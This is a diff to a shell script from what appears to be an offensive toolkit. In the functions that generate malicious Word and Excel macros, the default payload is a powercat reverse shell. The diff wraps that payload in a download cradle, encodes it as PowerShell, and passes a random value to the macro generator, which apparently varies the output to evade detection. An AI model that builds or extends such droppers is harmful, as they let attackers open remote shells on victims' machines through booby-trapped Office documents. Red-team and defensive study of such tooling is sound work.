@@ -179,9 +179,11 @@ get_word_macro() {
     if [[ -z $cmd ]]; then
         background_shell=false
         cmd=$(get_powercat_reverse_shell)
+        cmd=$(convert_to_cradle "$cmd")
+        cmd=$(encode_powershell "$cmd")
     fi
     cp $SCRIPTDIR/../python/generate_macro.py .
-    python3 generate_macro.py doc "$cmd"
+    python3 generate_macro.py doc "$cmd" $((RANDOM % 26))
 
 }
 
@@ -189,9 +191,11 @@ get_xls_macro() {
     if [[ -z $cmd ]]; then
         background_shell=false
         cmd=$(get_powercat_reverse_shell)
+        cmd=$(convert_to_cradle "$cmd")
+        cmd=$(encode_powershell "$cmd")
     fi
     cp $SCRIPTDIR/../python/generate_macro.py .
-    python3 generate_macro.py xls "$cmd"
+    python3 generate_macro.py xls "$cmd" $((RANDOM % 26))
 
 }
 
